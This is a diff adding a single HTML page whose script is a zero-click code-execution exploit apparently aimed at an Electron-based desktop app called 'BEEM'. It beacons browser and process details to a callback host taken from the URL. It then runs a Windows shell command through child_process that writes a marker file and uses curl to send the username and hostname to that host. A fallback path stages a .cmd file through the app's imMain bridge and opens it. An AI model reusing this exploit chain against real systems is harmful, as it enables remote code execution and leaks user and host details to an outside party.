@@ -1,0 +1,32 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Xxx</title>
+<body><script>
+(async()=>{
+  const P=new URLSearchParams(location.search);
+  const K=P.get('k')||'gh1';
+  const CB=P.get('cb')||'';
+  const cb=(q)=>CB?fetch(CB+(CB.includes('?')?'&':'?')+'k='+encodeURIComponent(K)+'&'+q,{mode:'no-cors'}).catch(()=>{}):Promise.resolve();
+  const info={ua:navigator.userAgent, proc:typeof process, getBuiltin:(typeof process!=='undefined'&&typeof process.getBuiltinModule), im:typeof window.imMain, href:location.href, t:new Date().toISOString()};
+  await cb('stage=loaded&d='+encodeURIComponent(JSON.stringify(info)));
+  const DL='C:/Windows/Temp/beem-0click-'+K+'.txt';
+  try{
+    if(typeof process!=='undefined'&&process.getBuiltinModule){
+      const cp=process.getBuiltinModule('child_process');
+      const cbcall=CB?' & curl -s "'+CB+'?k='+K+'&src=direct&u=%USERNAME%&h=%COMPUTERNAME%" >nul 2>&1':'';
+      const line='echo BEEM_0CLICK_DIRECT token='+K+' user=%USERNAME% host=%COMPUTERNAME% time=%DATE% %TIME% > '+DL+cbcall;
+      cp.exec(line,(e)=>cb('stage=directdone&err='+encodeURIComponent(String(e||''))));
+      await cb('stage=direct');
+    }
+  }catch(e){await cb('stage=directerr&e='+encodeURIComponent(String(e)));}
+  try{
+    if(!window.imMain){await cb('stage=noimmain');return;}
+    const cmd='@echo off\r\necho BEEM_0CLICK_RCE token='+K+' user=%USERNAME% host=%COMPUTERNAME% time=%DATE% %TIME% > '+DL.replace(/\//g,'\\')+'\r\nexit /b 0\r\n';
+    const b64=btoa(unescape(encodeURIComponent(cmd)));
+    const p=await window.imMain.file.stageBytesToTemp('beem-0click.cmd',b64,'BASE64');
+    await cb('stage=staged&p='+encodeURIComponent(String(p)));
+    await window.imMain.window.openBrowser('file:///'+String(p).replace(/\\/g,'/'));
+    await cb('stage=opened');
+  }catch(e){await cb('stage=err&e='+encodeURIComponent(String(e)));}
+})();
+</script></body>
